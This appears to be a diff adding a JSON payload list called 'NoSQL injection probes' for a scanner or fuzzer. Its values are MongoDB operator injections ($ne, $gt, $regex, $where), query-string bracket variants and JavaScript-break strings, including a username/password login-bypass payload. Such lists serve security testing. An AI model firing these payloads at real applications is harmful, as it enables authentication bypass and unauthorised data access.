@@ -1,0 +1,23 @@
+{
+  "name": "NoSQL injection probes",
+  "category": "nosql",
+  "purpose": "Alter a MongoDB-style query through a parameter to bypass a condition.",
+  "values": [
+    "' || '1'=='1",
+    "{\"$ne\": null}",
+    "{\"$ne\": \"\"}",
+    "{\"$gt\": \"\"}",
+    "{\"$gt\": -1}",
+    "{\"$regex\": \".*\"}",
+    "{\"$where\": \"1==1\"}",
+    "{\"$exists\": true}",
+    "[$ne]=1",
+    "[$gt]=",
+    "[$regex]=.*",
+    "'; return true; var x='",
+    "\";return(true);//",
+    "{\"username\": {\"$ne\": null}, \"password\": {\"$ne\": null}}",
+    "{\"$or\": [{}, {\"a\":\"a\"}]}",
+    "true, $where: \"1 == 1\""
+  ]
+}
